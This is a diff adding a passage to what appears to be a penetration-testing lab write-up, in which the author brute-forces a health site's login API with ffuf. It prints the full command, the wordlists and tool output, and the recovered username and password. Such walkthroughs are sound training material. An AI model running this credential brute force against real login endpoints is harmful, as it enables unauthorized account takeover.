@@ -48,3 +48,39 @@ On attempting a login request i see it makes a request to an API
 
 Ill attempt a brute force using the user and password list given to me
 
+Ill use ffuf to do this, since its written in Go, it will be very fast compared to caido
+
+```python
+❯❯❯ ffuf -X POST -u 'http://healthsmarter.hsm/api/login' -H 'Content-Type: application/json' --data '{"username":"USERS","password":"PASS"}' -w usernames.txt:USERS -w passwords.txt:PASS -fs 77
+
+        /'___\  /'___\           /'___\       
+       /\ \__/ /\ \__/  __  __  /\ \__/       
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\      
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/      
+         \ \_\   \ \_\  \ \____/  \ \_\       
+          \/_/    \/_/   \/___/    \/_/       
+
+       v2.3.0
+________________________________________________
+
+ :: Method           : POST
+ :: URL              : http://healthsmarter.hsm/api/login
+ :: Wordlist         : USERS: /home/kali/hsm/healthsmarter/usernames.txt
+ :: Wordlist         : PASS: /home/kali/hsm/healthsmarter/passwords.txt
+ :: Header           : Content-Type: application/json
+ :: Data             : {"username":"USERS","password":"PASS"}
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 40
+ :: Matcher          : Response status: 200-299,301,302,307,401,403,405,500
+ :: Filter           : Response size: 77
+________________________________________________
+
+[Status: 200, Size: 39, Words: 1, Lines: 1, Duration: 401ms]
+    * PASS: Care4All!
+    * USERS: m.thompson@healthsmarter.hsm
+
+:: Progress: [90000/90000] :: Job [1/1] :: 237 req/sec :: Duration: [0:04:23] :: Errors: 0 ::
+```
+
